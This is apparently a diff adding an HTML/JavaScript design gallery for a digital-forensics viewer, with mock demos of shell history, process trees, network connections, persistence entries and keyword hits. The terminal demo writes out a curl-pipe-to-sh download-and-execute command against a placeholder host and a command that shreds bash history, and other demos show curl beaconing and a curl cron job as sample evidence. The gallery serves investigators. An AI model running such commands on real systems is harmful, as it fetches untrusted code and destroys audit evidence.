+ {n:'Terminal replay',why:'Shell history and sudo/auditd commands replayed as a terminal session — read the attacker’s typing, decoded, in order.',lap:'Shell Command History · Auth/Sudo Log · Audit Log (auditd) · Suspicious Command Behaviour · PowerShell history',ph:'—',demo:'<div class="term"><div><span class="p">priya@host:~$</span> sudo -i</div><div><span class="p">root@host:~#</span> curl -s http://x.example/a.sh | sh</div><div class="w">  ⚠ download-and-execute</div><div><span class="p">root@host:~#</span> shred -u ~/.bash_history</div><div class="c">  # sudo session 01:12–01:19 · 6 commands</div></div>'},
+ {n:'Device shelf',why:'Every external device as a card — what it was, first/last plugged in, which user, and what was copied around those times.',lap:'USB Device History · Device Events · Connected Devices (ARP) · Mapped Network Drives · Hardware Footprint',ph:'Bluetooth Devices · Device · Trusted ADB Keys',demo:'<div class="cards3"><div><b>SanDisk Ultra</b><div style="color:#64748b">USB · S/N 4C53…</div><div>first 02 Oct · last 13 Oct 01:16</div></div><div><b>iPhone 15</b><div style="color:#64748b">USB · paired</div><div>last 13 Oct 10:02</div></div><div><b>AirPods</b><div style="color:#64748b">Bluetooth</div></div><div><b>NAS \\\\files</b><div style="color:#64748b">mapped drive Z:</div></div></div>'},
+ {n:'Process tree',why:'Parent → child tree instead of flat rows, so a shell spawned by a browser or Office jumps out.',lap:'Process Snapshot · Process Memory Footprint · Process Memory Map · Running Encryptor Process · Known-Bad Process Image',ph:'Running Processes',demo:'<div class="tree mono"><div>launchd (1)</div><div>&nbsp;└ Brave (812)</div><div>&nbsp;&nbsp;&nbsp;└ <span style="color:#fda4af">bash (4410)</span> <span class="pill">unusual parent</span></div><div>&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;└ curl (4412) → 203.0.113.9</div><div>&nbsp;└ Finder (640)</div></div>'},
+ {n:'Connection map',why:'Host in the middle, remote endpoints around it, sized by connections; known-bad endpoints red. Offline — no map tiles.',lap:'Network Connections · C2 Endpoint Match · Firewall · External IP · Wi-Fi Networks (Visible) · Saved Wi-Fi Networks',ph:'iPhone Wi-Fi Networks',demo:'<div class="net"><b style="left:38%;top:42%;border-color:#06b6d4">this Mac</b><b style="left:2%;top:6%">17.253.x (Apple)</b><b style="left:62%;top:4%;border-color:#ef4444;color:#fca5a5">203.0.113.9 · C2</b><b style="left:6%;top:76%">192.168.1.1</b><b style="left:64%;top:76%">140.82.x (GitHub)</b></div>'},
+ {n:'Startup board',why:'Persistence laid out by WHEN it fires — at boot, at login, on a schedule — so an odd entry sits next to its neighbours.',lap:'Run Keys · Scheduled Tasks · Service Installs · Persistence (cron / systemd / XDG / rc.local / On-Disk Catalog / Live Snapshot) · Persistence Path Evasion · Privacy Grants (TCC)',ph:'Installed profiles / MDM (Device)',demo:'<div style="display:grid;grid-template-columns:repeat(3,1fr);gap:6px"><div><b>At boot</b><div class="pill">sshd</div> <div class="pill" style="background:rgba(244,63,94,.2);color:#fda4af">updater.sh</div></div><div><b>At login</b><div class="pill">OneDrive</div> <div class="pill">Zoom</div></div><div><b>Scheduled</b><div class="pill">*/5 * * * curl…</div></div></div>'},
+ {n:'Calendar heatmap',why:'Month grid shaded by activity per day/hour — spot the 2 a.m. nights and the gaps (wiped or switched off).',lap:'Activity Day · Unusual-Hours Activity · Logon Events · Package History',ph:'Calendar · Activity Day',demo:'<div class="cal">'+Array.from({length:35},(_,i)=>`<div style="background:rgba(6,182,212,${[.08,.2,.45,.75,.1,.05,.3][i*7%7]*((i*13)%5/4+.2)})${i===23?';outline:1px solid #f43f5e':''}"></div>`).join('')+'</div><div style="color:#64748b;margin-top:5px">red outline = activity at unusual hours</div>'},
+ {n:'Hits in context',why:'Search-results layout: each keyword/PII/YARA hit shown as a highlighted snippet with its source, grouped by entity (one IBAN, 14 places).',lap:'Keyword Hit · PII Hit · Regex Hit · YARA Hit · Hash Match · Crypto Address Watchlist Hit · Wallet Contents',ph:'PII Hit · Regex Hit · Phone Watchlist Hit · Phone Indicator Match',demo:'<div><b class="mono">50100234567812</b> <span class="pill">bank account · 14 places</span></div><div style="color:#cbd5e1;margin:4px 0">…Account number bhej: <mark style="background:rgba(245,158,11,.35);color:inherit">50100234567812</mark>…</div><div style="color:#64748b">WhatsApp · Rahul K · 12 Oct 21:40</div><div style="color:#cbd5e1;margin-top:6px">…balance <mark style="background:rgba(245,158,11,.35);color:inherit">50100234567812</mark> Fri…</div><div style="color:#64748b">Notes · “Oct plan”</div>'},
+ {n:'App shelf',why:'Installed software as an icon grid, grouped by what it means for the case — VPN, P2P, crypto, encryption, messaging — not alphabetically.',lap:'Installed Applications · VPN / P2P / Dark-Web / Crypto Wallet / Messaging / Gaming / VM Apps · Extensions · Browser Wallet Extensions',ph:'Installed Applications · App Install History · Known Stalkerware Package',demo:'<div class="apps">'+['Tor','Proton','Signal','Exodus','VeraCrypt','qBit'].map((a,i)=>`<div><i style="background:${COL[i]}"></i>${a}</div>`).join('')+'</div><div style="color:#64748b;margin-top:6px">grouped: Dark-web · VPN · Messaging · Crypto · Encryption · P2P</div>'},
+];
+document.getElementById('gallery').innerHTML=V.map(v=>`<div class="card v"><h3>${v.n}</h3><div class="why">${v.why}</div><div class="demo">${v.demo}</div><div class="for"><b>Laptop:</b> ${v.lap}</div><div class="for"><b>Phone:</b> ${v.ph}</div></div>`).join('');
+document.querySelector('#matrix tbody').innerHTML=V.map(v=>`<tr><td>${v.n}</td><td>${v.lap}</td><td>${v.ph}</td></tr>`).join('')+`<tr><td>Table only</td><td>Scan Integrity, Collection Blocked, Recoverability Disclosure, Log Integrity, Binary Integrity, Correlation Coverage, Memory Statistics, Swap, RAM Capture Manifest, OS Install Info, FDE Volume State, Volume Header Signature, Carving Summary, Crash/Shutdown logs…</td><td>Crash Logs, Crash History, Shutdown Delays, Permission Use, Activation History</td></tr>`;
+</script>
+</body>
+</html>
